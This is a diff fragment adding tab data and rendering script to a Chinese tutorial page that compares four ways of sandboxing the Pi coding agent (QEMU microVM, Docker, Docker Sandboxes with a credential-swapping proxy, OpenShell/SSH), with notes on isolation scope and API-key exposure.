+          desc: "<strong>工具级局部隔离</strong>：Pi 主进程留在宿主机，通过覆盖 <code>Operations</code> 与 <code>user_bash</code> 把内置工具导进 QEMU 微型虚拟机，仅挂载当前项目到 <code>/workspace</code>。体验最接近原生，但注意其他宿主机扩展与环境变量 Key 仍需额外留意。",
+          metrics: [
+            { label: "隔离范围", value: "内置工具 + !命令" },
+            { label: "文件凭证安全", value: "留在宿主机 ✓" },
+            { label: "扩展绕过风险", value: "宿主机扩展未隔离" }
+          ]
+        },
+        {
+          id: "docker",
+          label: "② Plain Docker（整进程入容器）",
+          zoneTitle: "Plain Docker 本地容器",
+          desc: "<strong>最简单直接的整进程隔离</strong>：Pi、内置工具、<code>!</code> 命令和所有扩展全部关在容器里，彻底堵死扩展绕过。唯一要注意的是：如果用 <code>-e API_KEY</code> 直接传进容器，容器内的命令能读到这把钥匙（建议使用短命限额 Key，且绝不挂载宿主 <code>~/.pi/agent</code>）。",
+          metrics: [
+            { label: "隔离范围", value: "Pi + 工具 + 全部扩展 ✓" },
+            { label: "凭证暴露面", value: "容器内可见 env Key" },
+            { label: "上手难度", value: "最低（几行 Dockerfile）" }
+          ]
+        },
+        {
+          id: "sbx",
+          label: "③ Docker Sandboxes（代理换密钥 ★）",
+          zoneTitle: "Docker Sandboxes 托管沙箱",
+          desc: "<strong>最推荐的本地强隔离方案</strong>：整进程全在沙箱里，同时由<strong>宿主机代理</strong>保管真实 API Key / OAuth Token——沙箱里只能看到假占位符，只有发往官方 API 域名的请求才在出站瞬间被替换成真钥匙！就算中了 Prompt Injection 也偷不走真凭证。",
+          metrics: [
+            { label: "隔离范围", value: "Pi + 工具 + 全部扩展 ✓" },
+            { label: "凭证安全", value: "真密钥零暴露 ★" },
+            { label: "适合场景", value: "日常高危/半自动任务首选" }
+          ]
+        },
+        {
+          id: "openshell",
+          label: "④ OpenShell / SSH 远端隔离",
+          zoneTitle: "OpenShell 策略沙箱 / 远端主机",
+          desc: "<strong>企业级策略边界与远端执行</strong>：OpenShell 支持本地或远端策略沙箱（文件显式 <code>upload/download</code> 不直接挂宿主盘 + 精细网络出站策略 + 推理网关路由）；如果只是想把工具发到自己的云端机器执行，也可以用 220 行的 <code>ssh.ts</code> 扩展轻量实现。",
+          metrics: [
+            { label: "隔离范围", value: "文件 + 进程 + 网络 + 凭证 ★" },
+            { label: "宿主盘挂载", value: "无直接挂载（显式同步）" },
+            { label: "适合场景", value: "高敏代码 / 云端远端环境" }
+          ]
+        }
+      ];
+
+      (function initSbxLab() {
+        var root = document.getElementById("sbx-lab");
+        if (!root) return;
+        var tabsEl = root.querySelector("[data-sbx-tabs]");
+        var zoneTitle = root.querySelector("[data-sbx-zone-title]");
+        var descEl = root.querySelector("[data-sbx-desc]");
+        var metricsEl = root.querySelector("[data-sbx-metrics]");
+        var views = root.querySelectorAll("[data-sbx-view]");
+
+        sbxModes.forEach(function (m, i) {
+          var b = document.createElement("button");
+          b.type = "button";
+          b.className = "lab-tab";
+          b.textContent = m.label;
+          b.addEventListener("click", function () { render(i); });
+          tabsEl.appendChild(b);
+        });
+
+        function render(idx) {
+          var m = sbxModes[idx];
+          tabsEl.querySelectorAll(".lab-tab").forEach(function (b, i) {
+            b.classList.toggle("is-active", i === idx);
+          });
+          if (zoneTitle) zoneTitle.textContent = m.zoneTitle;
+          descEl.innerHTML = m.desc;
+          views.forEach(function (v) {
+            v.style.display = v.getAttribute("data-sbx-view") === m.id ? "inline" : "none";
+          });
+          metricsEl.innerHTML = m.metrics.map(function (kv) {
+            return '<div class="cache-metric"><span>' + kv.label + '</span><strong>' + kv.value + '</strong></div>';
+          }).join("");
+        }
+        render(2);
+      })();
+    });
+  </script>
+</body>
+</html>
